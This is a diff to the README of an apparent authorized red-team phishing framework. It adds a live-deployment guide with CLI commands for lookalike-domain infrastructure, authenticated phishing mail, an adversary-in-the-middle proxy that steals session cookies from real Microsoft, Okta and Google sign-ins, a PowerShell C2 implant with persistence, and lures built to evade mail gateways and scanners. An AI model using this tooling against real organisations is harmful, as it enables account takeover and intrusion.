@@ -62,17 +62,86 @@ segf --db ~/.segf/segf.db report --engagement ACME-RT-2026-014 --out report.html
 | Mailbox intel | `segf/recon/emailintel.py` | Catch-all detection first, then rate-limited RCPT verification per provider pacing; pattern discovery with a few confirmed probes |
 | Targeting | `segf/recon/graph.py` | Role/dept/seniority/reachability scoring, crown-jewel mapping, manager-graph paths, DOT/Mermaid export |
 | Pretexts | `segf/pretext/` | 10 stock pretexts (MFA re-enrollment, VPN cert, doc share, payroll, BEC remittance, HR policy, calendar, vishing script, smishing, USB), per-token variant assignment, personalisation, spam lint, optional LLM rewrite via any OpenAI-compatible endpoint (`SEGF_LLM_BASE`) |
-| Delivery | `segf/phish/sender.py` | Per-recipient tokens, HTML+text MIME, tracking pixel, DKIM signing, auth'd SMTP relay, token-bucket rate limit + jitter, dry-run default |
+| Delivery | `segf/phish/sender.py` | Per-recipient tokens, HTML+text MIME, tracking pixel, DMARC-aligned DKIM signing (sender-domain preflight via `segf mail-check`), authenticated SMTP relay (587/STARTTLS, password via env) or direct-to-MX delivery, token-bucket rate limit + jitter, dry-run default |
 | Capture | `segf/phish/landing.py` + templates | Login clone and blurred document-preview flow; open/click/credential events per person; awareness (education redirect) or relay mode |
-| AiTM | `segf/aitm/proxy.py` | TLS-terminating reverse proxy to the real IdP: rewrites redirects/cookies/bodies, captures bodies + session cookies, replays a captured session against the IdP to prove impact |
-| C2 | `segf/c2/` | PSK bootstrap → per-session AES-256-GCM frames with sequence/AA​D replay binding, jittered beacon (`--once` for testing, kill date, sleep/jitter/sysinfo commands), HTTPS tasking with 10-minute dispatched-task retry, DNS TXT tunnel fallback (authoritative server + client) |
-| Lures | `segf/lures/gen.py` | PowerShell stagers (TLS 1.2, optional AMSI block) / VBS, HTA, COM-generated LNK, hand-built ISO9660 image, minimal PDF decoy — bundled per engagement |
-| Infra | `segf/infra/provision.py` | Generates (never applies) lookalike-domain DNS zone (SPF/DKIM/DMARC-reject/CAA), Caddy/nginx vhosts, teardown notes, health checks |
+| AiTM | `segf/aitm/proxy.py` | Multi-host reverse proxy to the real IdP (`--upstream-map` per public host for M365/Okta/Google hops, wildcard LE certs or Caddy `--behind-proxy`): rewrites redirects/cookies/bodies, binds per-victim session jars via entry-token links (NAT-safe), captures bodies + session cookies, replays a captured session against the IdP to prove impact |
+| C2 | `segf/c2/` | PSK bootstrap → per-session AES-256-GCM frames with sequence/AA​D replay binding, jittered beacon (`--once` for testing, kill date, sleep/jitter/sysinfo commands), Native PowerShell 5.1 implant (`segf beacon-ps`, protocol v2 AES-CBC+HMAC auto-detected per frame) and Python beacon (AES-256-GCM), system-proxy egress, browser UA, download/upload/ps/persist tasks, HTTPS tasking with dispatched-task retry, fragmented DNS TXT tunnel fallback (multi-query reassembly, authoritative server + client) |
+| Lures | `segf/lures/gen.py` | PowerShell stagers (TLS 1.2, optional AMSI block) / VBS, HTA, WSF polyglot, COM-generated LNK, hand-built ISO9660 image, HTML-smuggling single-file dropper, minimal PDF decoy, optional baked-in PowerShell beacon — bundled per engagement, hostable via `segf lures serve` |
+| Infra | `segf/infra/provision.py` | Generates lookalike-domain DNS zone (SPF/DKIM/DMARC-reject/CAA), Caddy vhosts with automatic Let's Encrypt (or certbot via `infra certify`), full VPS deployment kit (`infra deploy`: Caddyfile + systemd units + install/teardown scripts), health checks. Still never registers domains or calls cloud APIs — that step stays with the operator holding the RoE |
 | Report | `segf/report/report.py` | Funnel metrics, findings with remediation, org model, C2 evidence, full audit timeline; passwords reduced to a digest prefix |
+
+## Real-world deployment (VPS + real IdPs)
+
+The lab quick-start above is for loopback rehearsal. A live engagement runs
+the same code on an operator VPS in front of the real identity provider:
+
+```
+                          clients (browsers / mail gateways)
+                                    |
+        DNS: lookalike zone (SPF/DKIM/DMARC)          LE certs (Caddy ACME)
+                                    |
+   login.<lookalike> --443--> Caddy --+--> landing   127.0.0.1:8080  (--trust-proxy, --block-scanners, --idp microsoft|okta|google)
+   signin.<lookalike> -443--> Caddy --+--> AiTM      127.0.0.1:8443  (--behind-proxy --trust-proxy --upstream-map ...)
+   cdn.<lookalike> ----443--> Caddy --+--> C2 HTTPS  127.0.0.1:9443  (--trust-proxy)
+   t.<lookalike> ------53/udp--------> DNS tunnel (authoritative, delegated NS)
+                                    |
+                        AiTM --upstream-map--> login.microsoftonline.com
+                                               account.activedirectory.windowsazure.com
+                                               login.live.com   (per-host mapping, wildcard LE cert)
+```
+
+1. **Register the lookalike domain, publish DNS.** `segf infra plan <domain>
+   --ip <vps-ip>` emits the zone (A/MX/SPF/DKIM/DMARC p=reject/CAA/NS).
+   Warming tip: publish http(s) content on the apex/www before the send wave.
+2. **Generate the deployment kit.** `segf infra deploy <domain> --out-dir deploy
+   --landing-domain ... --aitm-domain ... --c2-domain ... --campaign ...`
+   writes a Caddyfile (automatic Let's Encrypt), systemd units, install.sh and
+   teardown.sh. Run install.sh on the VPS; units keep backends behind Caddy
+   with real client IPs (X-Forwarded-For) and per-victim capture keys.
+   Alternative without Caddy: `segf infra certify <domain> --email ...`
+   (certbot) and `--cert auto:<domain>` on each service.
+3. **Mail that authenticates.** Sender domain is operator-owned and separate
+   from the target and landing domains. `segf mail-check <sender-domain>
+   --selector segf1` verifies SPF/DKIM/DMARC alignment before you send;
+   `phish send --live --sender-domain <domain> --dkim-key ... --smtp-host
+   <relay> --smtp-port 587 --smtp-security starttls --smtp-password-env
+   SEGF_SMTP_PASS --strict-mail` signs with aligned DKIM and refuses
+   unaligned From/DKIM pairs. No relay account? `--direct-mx` delivers
+   straight to recipient MX:25.
+4. **AiTM against real IdPs (M365 / Okta / Google).** IdPs hop between hosts,
+   so map each public host to its upstream:
+   `segf --scope roe.json aitm serve --upstream https://login.microsoftonline.com
+   --upstream-map "login.<lk>=https://login.microsoftonline.com,sts.<lk>=https://account.activedirectory.windowsazure.com"
+   --public-base https://login.<lk> --campaign <name> --behind-proxy
+   --trust-proxy --authorization <ref>`.
+   Email links point at `https://signin.<lk>/t/<token>`; the entry binds the
+   victim token so session jars stay per-person behind corporate NAT.
+   The real IdP hosts must be listed in the RoE `allowed_hosts` (see
+   `examples/scope.real.template.json`) — the proxy refuses unlisted upstreams.
+5. **Implants that run on real Windows.** `segf beacon-ps --url
+   https://cdn.<lk> --psk-env SEGF_C2_PSK --out beacon.ps1` builds a native
+   PowerShell 5.1 implant (no Python on target): AES-CBC+HMAC v2 frames,
+   system-comproxy egress with the user's credentials, browser UA, jittered
+   sleep, kill date. Host beacon.ps1 on the VPS (`segf lures serve --dir
+   bundle`) and point a generic cradle at it, or bake it into the lure bundle
+   (`segf lures build ... --psk-env SEGF_C2_PSK --c2-url https://cdn.<lk>`).
+   Tasks: any `cmd` line, `sysinfo`, `sleep N`, `jitter N`,
+   `download <url> <path>`, `upload <path>`, `ps <b64-utf16le>`,
+   `persist on|off` (scheduled task; only when the RoE allows persistence).
+   The Python beacon remains for lab/Linux hosts and DNS-only egress.
+6. **Lures that survive gateways.** Bundle now includes HTA, WSF polyglot,
+   COM LNK (`<title>.pdf.lnk` — displays as a PDF with extension hiding),
+   ISO9660 image, PDF decoy, PowerShell beacon and an optional single-file
+   HTML smuggle (`--html-smuggle`) that reconstructs the ISO in-browser from
+   base64 — the gateway sees one benign .html attachment.
+
+Scanner hygiene: `landing-serve --block-scanners` answers mail-gateway
+pre-click scanners (Proofpoint/Mimecast/urlscan/bots) with a benign 404 so
+tokens and click metrics stay human-only.
 
 ## Scope file
 
-See `examples/scope.example.json`. Mandatory: `engagement`, `client`,
+See `examples/scope.example.json` (lab) or `examples/scope.real.template.json` (live IdP hosts pre-listed for AiTM). Mandatory: `engagement`, `client`,
 `authorized_by`, `authorization_ref`, `window.start/end`. Live mail also
 requires `--authorization <authorization_ref>` exactly as written in the file.
 
@@ -81,8 +150,10 @@ requires `--authorization <authorization_ref>` exactly as written in the file.
 - No scope file → no engagement, no import, no send, no proxy upstream.
 - Denied hosts win over allowed globs; unknown domains fail closed.
 - Campaigns cannot be re-sent once marked `sent`; create a new wave instead.
-- Implant has no persistence, a bounded `--kill-hours`, and executes only
-  operator-issued commands; task output is capped and stored as evidence.
+- Implant persistence is off by default and only installs on an explicit
+  operator `persist on` task (check it against the RoE's forbidden actions);
+  implants carry a bounded `--kill-hours` and execute only operator-issued
+  commands; task output is capped and stored as evidence.
 - Reports never contain plaintext passwords.
 
 This is an authorized-testing tool: run it only against organisations and
@@ -91,7 +162,7 @@ systems you are contracted to test, within the signed RoE.
 ## Tests
 
 ```bash
-python tests/test_smoke.py     # 41 checks, loopback only, temp DB
+python tests/test_smoke.py     # 75 checks, loopback only, temp DB (incl. live PS-beacon & AiTM/DNS flows where the host allows)
 ```
 
 Covers scope gates, import/scoring, DNS codec, DKIM, pretext rendering,
